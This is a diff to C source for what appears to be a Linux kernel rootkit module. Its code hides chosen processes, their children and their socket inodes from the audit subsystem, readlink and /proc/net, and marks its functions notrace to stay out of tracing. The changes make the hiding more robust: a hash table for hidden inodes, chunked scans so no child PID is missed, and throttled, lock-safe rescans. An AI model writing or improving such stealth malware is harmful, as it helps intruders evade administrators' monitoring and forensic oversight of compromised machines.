@@ -17,32 +17,51 @@ static struct audit_buffer *(*orig_audit_log_start)(struct audit_context *ctx, g
 static atomic_t blocked_audits = ATOMIC_INIT(0);
 static atomic_t total_audits = ATOMIC_INIT(0);
 
-#define MAX_HIDDEN_INODES 256
-static unsigned long hidden_socket_inodes[MAX_HIDDEN_INODES];
+/* Hidden-socket inode tracker: 4096 unique inodes, stored in a fixed
+ * open-addressed hash (8192 slots, load <= 0.5) so add/lookup are O(1) in
+ * irq-disabled context. C28 pins >256 inodes; the old 4096-entry linear
+ * array made every scan O(n^2) under spin_lock_irqsave. */
+#define MAX_HIDDEN_INODES 4096
+#define NCH_INODE_HASH_BITS 13
+#define NCH_INODE_HASH_SIZE (1U << NCH_INODE_HASH_BITS)
+#define NCH_INODE_HASH_MASK (NCH_INODE_HASH_SIZE - 1U)
+static unsigned long hidden_socket_inodes[NCH_INODE_HASH_SIZE];
 static int hidden_inode_count = 0;
 static DEFINE_SPINLOCK(hidden_inode_lock);
+
+static notrace unsigned int nch_inode_hash(unsigned long ino)
+{
+    u64 h = (u64)ino * 0x9E3779B97F4A7C15ULL;
+    return (unsigned int)(h >> (64 - NCH_INODE_HASH_BITS)) & NCH_INODE_HASH_MASK;
+}
 
 notrace void add_hidden_socket_inode(unsigned long ino)
 {
     unsigned long flags;
-    int i;
-    
+    unsigned int h, probes;
+
     if (ino == 0)
         return;
-    
+
     spin_lock_irqsave(&hidden_inode_lock, flags);
-    
-    for (i = 0; i < hidden_inode_count; i++) {
-        if (hidden_socket_inodes[i] == ino) {
+    if (hidden_inode_count >= MAX_HIDDEN_INODES) {
+        spin_unlock_irqrestore(&hidden_inode_lock, flags);
+        return;
+    }
+    h = nch_inode_hash(ino);
+    for (probes = 0; probes < NCH_INODE_HASH_SIZE; probes++) {
+        unsigned long *slot = &hidden_socket_inodes[h];
+        if (*slot == ino) {
             spin_unlock_irqrestore(&hidden_inode_lock, flags);
             return;
         }
+        if (*slot == 0) {
+            *slot = ino;
+            hidden_inode_count++;
+            break;
+        }
+        h = (h + 1U) & NCH_INODE_HASH_MASK;
     }
-    
-    if (hidden_inode_count < MAX_HIDDEN_INODES) {
-        hidden_socket_inodes[hidden_inode_count++] = ino;
-    }
-    
     spin_unlock_irqrestore(&hidden_inode_lock, flags);
 }
 
@@ -61,23 +80,28 @@ EXPORT_SYMBOL(hidden_socket_inode_count);
 notrace bool is_inode_hidden(unsigned long ino)
 {
     unsigned long flags;
-    int i;
+    unsigned int h, probes;
     bool found = false;
-    
+
     if (ino == 0)
         return false;
-    
+
     spin_lock_irqsave(&hidden_inode_lock, flags);
-    
-    for (i = 0; i < hidden_inode_count; i++) {
-        if (hidden_socket_inodes[i] == ino) {
-            found = true;
-            break;
+    if (hidden_inode_count) {
+        h = nch_inode_hash(ino);
+        for (probes = 0; probes < NCH_INODE_HASH_SIZE; probes++) {
+            unsigned long slot = hidden_socket_inodes[h];
+            if (slot == 0)
+                break;
+            if (slot == ino) {
+                found = true;
+                break;
+            }
+            h = (h + 1U) & NCH_INODE_HASH_MASK;
         }
     }
-    
     spin_unlock_irqrestore(&hidden_inode_lock, flags);
-    
+
     return found;
 }
 
@@ -91,10 +115,28 @@ notrace bool is_inode_hidden(unsigned long ino)
  * concurrent close may already have dropped the last reference to the
  * struct file.
  * Hidden/child counts are appended to concurrently, so they are snapshotted
- * under hidden_pids_lock; child_pids can hold 16384 entries (too much for
- * the stack at this call depth), so that scan is capped. */
+ * under hidden_pids_lock. child_pids can hold 16384 entries (too much for
+ * one stack array at this call depth), so scan them in bounded chunks with
+ * child_pids_snapshot_range() — no child is skipped. */
 #define AUDIT_SCAN_HIDDEN_MAX  MAX_HIDDEN_PIDS
-#define AUDIT_SCAN_CHILD_MAX   512
+#define AUDIT_SCAN_CHILD_CHUNK 512
+
+/* Serialised scan state. The task walk is expensive (all hidden PIDs plus
+ * every child PID, each with task_lock + files->file_lock), and readlink /
+ * /proc/net readers can trigger it from unprivileged code. Serialize with
+ * trylock (atomic-safe for kprobe pre-handlers), throttle non-forced scans,
+ * and force an immediate rescan when hidden_pids generation changes. */
+static DEFINE_SPINLOCK(nch_socket_scan_lock);
+static atomic_t nch_socket_scan_gen = ATOMIC_INIT(0);
+static atomic_t nch_socket_scan_done_gen = ATOMIC_INIT(-1);
+static unsigned long nch_socket_scan_last_jiffies;
+static int scan_hidden_pids_buf[AUDIT_SCAN_HIDDEN_MAX];
+static int scan_child_pids_buf[AUDIT_SCAN_CHILD_CHUNK];
+
+notrace void nch_bump_socket_scan_gen(void)
+{
+    atomic_inc(&nch_socket_scan_gen);
+}
 
 notrace static void scan_task_sockets(struct task_struct *task)
 {
@@ -154,26 +196,65 @@ notrace static void scan_pid_list(const int *pids, int n)
     }
 }
 
-notrace static void scan_hidden_process_sockets(void)
+static notrace void scan_hidden_process_sockets_locked(void)
 {
-    int hidden[AUDIT_SCAN_HIDDEN_MAX];
-    int children[AUDIT_SCAN_CHILD_MAX];
-    int nh, nc;
+    int nh, nc, start = 0;
 
-    nh = hidden_pids_snapshot(hidden, AUDIT_SCAN_HIDDEN_MAX);
-    nc = child_pids_snapshot(children, AUDIT_SCAN_CHILD_MAX);
-    scan_pid_list(hidden, nh);
-    scan_pid_list(children, nc);
+    nh = hidden_pids_snapshot(scan_hidden_pids_buf, AUDIT_SCAN_HIDDEN_MAX);
+    scan_pid_list(scan_hidden_pids_buf, nh);
+    do {
+        nc = child_pids_snapshot_range(start, scan_child_pids_buf,
+                                       AUDIT_SCAN_CHILD_CHUNK);
+        if (nc <= 0)
+            break;
+        scan_pid_list(scan_child_pids_buf, nc);
+        start += nc;
+    } while (nc == AUDIT_SCAN_CHILD_CHUNK);
 }
 
-/* Exported wrapper for the prctl auto-hide path (hidden_pids.c): a
- * freshly hidden process's socket inodes must be registered before the
- * next audit message happens to arrive. */
+/* Force a scan (prctl hide-time path). Never sleeps: trylock so a caller in
+ * atomic/kprobe context cannot deadlock; if another scan is running, skip
+ * and let that scan register the inodes. */
+notrace void nch_scan_hidden_process_sockets_force(void)
+{
+    unsigned long flags;
+    int gen;
+
+    if (hidden_live_count() == 0 && child_pid_count() == 0) {
+        atomic_set(&nch_socket_scan_done_gen,
+                   atomic_read(&nch_socket_scan_gen));
+        return;
+    }
+    if (!spin_trylock_irqsave(&nch_socket_scan_lock, flags))
+        return;
+    gen = atomic_read(&nch_socket_scan_gen);
+    scan_hidden_process_sockets_locked();
+    atomic_set(&nch_socket_scan_done_gen, gen);
+    nch_socket_scan_last_jiffies = jiffies;
+    spin_unlock_irqrestore(&nch_socket_scan_lock, flags);
+}
+
+/* Throttled scan for read paths (readlink, /proc/net/..., audit). A PID-table
+ * generation change bypasses the throttle; repeated misses within HZ/10 are
+ * O(1). If the scan is already running, skip: the in-flight scan is at
+ * least as fresh as this caller's view. */
 notrace void nch_scan_hidden_process_sockets(void)
 {
-    scan_hidden_process_sockets();
+    int gen = atomic_read(&nch_socket_scan_gen);
+    int done = atomic_read(&nch_socket_scan_done_gen);
+
+    if (hidden_live_count() == 0 && child_pid_count() == 0) {
+        atomic_set(&nch_socket_scan_done_gen, gen);
+        return;
+    }
+    if (gen == done &&
+        time_before(jiffies, READ_ONCE(nch_socket_scan_last_jiffies) +
+                                max_t(unsigned long, 1, HZ / 10)))
+        return;
+    nch_scan_hidden_process_sockets_force();
 }
 EXPORT_SYMBOL(nch_scan_hidden_process_sockets);
+EXPORT_SYMBOL(nch_scan_hidden_process_sockets_force);
 
 static notrace const char* find_substring_safe(const char *haystack, size_t haystack_len, 
                                                const char *needle, size_t needle_len)
@@ -409,7 +490,7 @@ static notrace bool should_block_audit_msg(const char *payload, size_t payload_l
     pid_t msg_pid;
     unsigned long socket_ino;
 
-    scan_hidden_process_sockets();
+    nch_scan_hidden_process_sockets();
 
     msg_pid = extract_pid_from_audit_msg(payload, payload_len);
     if (msg_pid > 0 && (is_hidden_pid(msg_pid) || is_child_pid(msg_pid) ||
